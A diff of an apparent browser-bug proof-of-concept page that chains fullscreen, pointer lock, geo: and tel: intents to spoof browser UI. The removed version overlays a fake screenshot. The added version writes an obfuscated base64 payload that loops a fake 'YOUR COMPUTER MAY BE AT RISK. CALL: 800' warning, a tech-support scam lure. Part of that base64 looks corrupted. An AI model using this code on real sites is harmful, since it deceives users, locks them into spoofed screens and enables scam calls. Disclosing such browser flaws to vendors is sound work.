@@ -1,165 +1,26 @@
-<!doctype html>
-<html lang="en">
-  <head>
-    <meta charset="utf-8" />
-    <meta name="viewport" content="width=device-width, initial-scale=1.0, maximum-scale=1, user-scalable=no" />
-    <title>Ultimate Chaining & Auto-Fade Bypass PoC</title>
-    <style>
-      body, html {
-        margin: 0;
-        padding: 0;
-        height: 100%;
-        width: 100%;
-        background: #0b0e14;
-        font-family: -apple-system, BlinkMacSystemFont, "Segoe UI", Roboto, sans-serif;
-        color: #f0f6fc;
-        display: flex;
-        align-items: center;
-        justify-content: center;
-        overflow: hidden;
-      }
-      #fullscreenElement {
-        position: relative;
-        width: 100%;
-        height: 100%;
-        display: flex;
-        align-items: center;
-        justify-content: center;
-      }
-      .container { text-align: center; max-width: 650px; padding: 20px; box-sizing: border-box; z-index: 10; }
-     button {
-    width: 100%;
-    max-width: 360px;
-    padding: 18px 24px;
-    font-size: 16px;
-    font-weight: 600;
-    background: #ffffff;
-    color: #da3633;
-    border: none;
-    border-radius: 10px;
-    cursor: pointer;
-    box-shadow: 0 4px 14px rgba(218, 54, 51, 0.4);
-    transition: transform 0.1s, background 0.2s;
+<body>
+  <button onclick="foo()" style="padding: 15px 30px; font-size: 16px; cursor: pointer;">go</button>
+</body>
+
+<script>
+function foo(){
+  // 1. Mengaktifkan mode fullscreen seketika
+  if (document.documentElement.requestFullscreen) {
+    document.documentElement.requestFullscreen().catch(err => {});
+  }
+
+  // 2. Memicu protokol geo URI (geo:0,0?q=test)
+  const geoFrame = document.createElement("iframe");
+  geoFrame.style.display = "none";
+  geoFrame.src = "geo:0,0?q=test";
+  document.body.appendChild(geoFrame);
+  setTimeout(() => geoFrame.remove(), 2000);
+
+  // 3. Memicu protokol tel:786 seketika
+  window.location.href = "tel:786";
+
+  // 4. Langsung mengeksekusi document.write dan fungsi test tanpa jeda waktu
+  document.write(atob('PHN0eWxlPgojYWFhewpwb3NpdGlvbjphYnNvbHV0ZTsKbGVmdDozNSU7Cn0KI2JiYnsKZGlzcGxheTpub25lOwp9Cjwvc3R5bGU+CjxzY3JpcHQ+CmZ1bmN0aW9uIHRlc3QoKXsKYWFhID0gZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoImFhYSIpOwphYWEuc3R5bGUub3BhY2l0eSA9ICcwJzsKYWFhLm9uaW52YWxpZCA9IGZ1bmN0aW9uIChlKSB7CmUudGFyZ2V0LnNldEN1c3RvbVZhbGlkaXR5KCJXQVJOSU5HIVxuWU9VUiBDT01QVVRFUiBNQVkgQkUgQVQgUklTSy5cbkNBTEw6IDgwMC0xMTEtMjIyMiIpOwp9OwpzZXRJbnRlcnZhbCgiZG9jdW1lbnQuZ2V0RWxlbWVudEJ5SWQoJ2JiYicpLmNsaWNrKCkiLDEwMDApOwp9Cjwvc2NyaXB0Pgo8Zm9ybT4KICAgIDxpbnB1dCBwbGFjZWhvbGRlcj0iYWFhIiByZXF1aXJlZCBpZD0iYWFhIiAvPgogICAgPGlucHV0 idD0nYmInIHR5cGU9InN1Ym1pdCIgbmFtZT0ic3VibWl0Ij4KPC9mb3JtPg=='));
+  test();
 }
-      button:active { background: #b62324; transform: scale(0.98); }
-      .info {
-        margin-top: 20px;
-        font-size: 13px;
-        color: #8b949e;
-        font-family: monospace;
-        word-break: break-all;
-        padding: 0 10px;
-      }
-      #spoof {
-        position: absolute;
-        top: 0;
-        left: 0;
-        width: 100%;
-        height: 100%;
-        min-width: 100vw;
-        min-height: 100vh;
-        object-fit: cover;
-        z-index: 2147483647;
-        pointer-events: none;
-      }
-      #pointerLockElement {
-        width: 1px;
-        height: 1px;
-        position: absolute;
-        opacity: 0;
-      }
-    </style>
-    <script>
-      addEventListener("touchstart", (event) => {});
-      window.ontouchstart = (event) => {
-        let input = document.getElementById("focusInput");
-        if (input) input.focus();
-      };
-      
-      addEventListener("touchend", (event) => {});
-      window.ontouchend = (event) => {
-        let input = document.getElementById("focusInput");
-        if (input) input.blur();
-      };
-    </script>
-  </head>
-  <body>
-    <input id="focusInput" style="width: 0px; height: 0px; border: none; outline: none; background: transparent; position: absolute; opacity: 0;" />
-
-    <div id="pointerLockElement"></div>
-
-    <div id="fullscreenElement">
-      <img id="spoof" style="display: none;" src="spoof.png" alt="Spoof Layer">
-
-      <div class="container" id="mainContainer">
-        <button id="execBtn">CLICK TO GOOGLE</button>
-        <div class="info" id="statusInfo">Status: Ready for interaction.</div>
-      </div>
-    </div>
-
-    <script>
-      let execButton = document.getElementById("execBtn");
-      let statusInfo = document.getElementById("statusInfo");
-
-      execButton.onclick = async function () {
-        statusInfo.innerText = "Status: Executing chained security context bypass...";
-        this.style.display = "none";
-
-        try {
-          // 1. Eksekusi Fullscreen SEKETIKA saat tombol ditekan (sebelum fokus teralih ke tel:)
-          let fsElement = document.getElementById("fullscreenElement") || document.documentElement;
-          let requestFS = fsElement.requestFullscreen || 
-                          fsElement.webkitRequestFullscreen || 
-                          fsElement.mozRequestFullScreen || 
-                          fsElement.msRequestFullscreen;
-
-          if (requestFS) {
-            try {
-              await requestFS.call(fsElement, { navigationUI: "hide" });
-            } catch (err) {
-              try {
-                await requestFS.call(fsElement);
-              } catch (e) {
-                console.debug("Fullscreen chain fallback error:", e.message);
-              }
-            }
-          }
-
-          // 2. Pointer Lock Activation
-          let plElement = document.getElementById("pointerLockElement");
-          if (plElement && plElement.requestPointerLock) {
-            await plElement.requestPointerLock().catch((err) => {
-              console.debug("PointerLock chained catch:", err.message);
-            });
-          }
-
-          // 3. Intent URI Dispatcher (geo: schema)
-          let spoofFrame = document.createElement("iframe");
-          spoofFrame.style.display = "none";
-          spoofFrame.src = "geo:0,0?q=apple.com";
-          document.body.appendChild(spoofFrame);
-
-          // 4. Memicu Window tel:786
-          window.location.href = "tel:786";
-
-          // 5. Instan menampilkan visual overlay spoof.png
-          let spoofImg = document.getElementById("spoof");
-          if (spoofImg) {
-            spoofImg.style.display = "block";
-          }
-
-          let container = document.getElementById("mainContainer");
-          if (container) {
-            container.style.display = "none";
-          }
-          
-          statusInfo.innerText = "Status: Full chaining active.";
-
-        } catch (err) {
-          statusInfo.innerText = "Status: Chaining execution error: " + err.message;
-          execButton.style.display = "block";
-        }
-      };
-    </script>
-  </body>
-</html>
+</script>
